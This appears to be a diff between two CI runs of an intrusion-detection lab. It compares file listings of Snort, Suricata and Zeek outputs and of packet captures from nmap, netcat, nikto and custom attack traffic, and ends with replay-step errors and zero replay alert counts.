 [rget sens /tmp/ids2/logs-zeek.txt failed]
--rw-rw-r-- 1 lab lab 24030 Dec 26 19:08 /tmp/ids2-zeek.tgz
+-rw-rw-r-- 1 lab lab 17846 Dec 26 20:18 /tmp/ids2-zeek.tgz
 artifacts/ids/Part2:
-total 48
--rw-r--r-- 1 runner runner  6216 Dec 26 19:07 alerts-snort.txt
--rw-r--r-- 1 runner runner     0 Dec 26 19:07 alerts-suricata.txt
--rw-r--r-- 1 runner runner  4723 Dec 26 18:28 replay-snort.txt
--rw-r--r-- 1 runner runner  5839 Dec 26 18:28 replay-suricata.txt
--rw-r--r-- 1 runner runner 24030 Dec 26 19:08 zeek-logs.tgz
+total 44
+-rw-r--r-- 1 runner runner  6081 Dec 26 20:17 alerts-snort.txt
+-rw-r--r-- 1 runner runner     0 Dec 26 20:17 alerts-suricata.txt
+-rw-r--r-- 1 runner runner  6216 Dec 26 19:46 replay-snort.txt
+-rw-r--r-- 1 runner runner  7643 Dec 26 19:46 replay-suricata.txt
+-rw-r--r-- 1 runner runner 17846 Dec 26 20:18 zeek-logs.tgz
 
 artifacts/pcaps:
-total 27560
--rw-r--r-- 1 runner runner      558 Dec 26 18:48 part1-netcat-shell.txt
--rw-r--r-- 1 runner runner     4275 Dec 26 18:48 part1-netcat.pcap
--rw-r--r-- 1 runner runner     1650 Dec 26 18:47 part1-nmap-scan.txt
--rw-r--r-- 1 runner runner   225171 Dec 26 18:47 part1-nmap.pcap
--rw-r--r-- 1 runner runner  5600353 Dec 26 19:08 part2-attacks.pcap
--rw-r--r-- 1 runner runner 22360831 Dec 26 18:28 part4-custom-attack.pcap
--rw-r--r-- 1 runner runner     4127 Dec 26 18:28 part4-nikto.txt
--rw-r--r-- 1 runner runner      760 Dec 26 18:28 part4-nmap-scan.txt
+total 24000
+-rw-r--r-- 1 runner runner      558 Dec 26 20:04 part1-netcat-shell.txt
+-rw-r--r-- 1 runner runner     5259 Dec 26 20:04 part1-netcat.pcap
+-rw-r--r-- 1 runner runner     2272 Dec 26 20:03 part1-nmap-scan.txt
+-rw-r--r-- 1 runner runner   245699 Dec 26 20:03 part1-nmap.pcap
+-rw-r--r-- 1 runner runner  1738807 Dec 26 20:18 part2-attacks.pcap
+-rw-r--r-- 1 runner runner 22558032 Dec 26 19:46 part4-custom-attack.pcap
+-rw-r--r-- 1 runner runner     4127 Dec 26 19:46 part4-nikto.txt
+-rw-r--r-- 1 runner runner      761 Dec 26 19:46 part4-nmap-scan.txt
 ### offline replay of the part 2 capture against the same rules
-/home/runner/work/_temp/511ac197-cbdc-413f-9e29-a4a25671b985.sh: line 39: /tmp/rep2/alert: No such file or directory
-/home/runner/work/_temp/511ac197-cbdc-413f-9e29-a4a25671b985.sh: line 39: /tmp/rep2/fast.log: No such file or directory
+/home/runner/work/_temp/8bff4745-2720-45d1-8412-0126a136e253.sh: line 42: /tmp/rep2/alert: No such file or directory
+/home/runner/work/_temp/8bff4745-2720-45d1-8412-0126a136e253.sh: line 42: /tmp/rep2/fast.log: No such file or directory
 snort_replay=0 suricata_replay=0
